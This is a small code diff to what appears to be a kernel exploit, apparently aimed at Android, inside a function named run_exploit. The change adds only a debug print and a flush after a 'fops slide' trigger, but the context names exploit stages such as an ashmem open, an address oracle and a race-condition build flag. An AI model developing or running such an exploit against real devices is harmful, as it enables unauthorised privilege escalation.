@@ -588,6 +588,9 @@ int run_exploit(int argc, char **argv) {
       }
     }
     int triggered = app_trigger_fops_slide_route();
+    pr_info("fzc2 fops writer returned triggered=%d before ashmem open\n",
+            triggered);
+    fflush(NULL);
 #if defined(APP_PHYS_VIRTUAL_BASE_ORACLE) && APP_PHYS_VIRTUAL_BASE_ORACLE
 #if !defined(APP_S928_STABLE_RACE) || !APP_S928_STABLE_RACE
     pr_info("app fops stage=trigger-return attempt=%d triggered=%d\n",
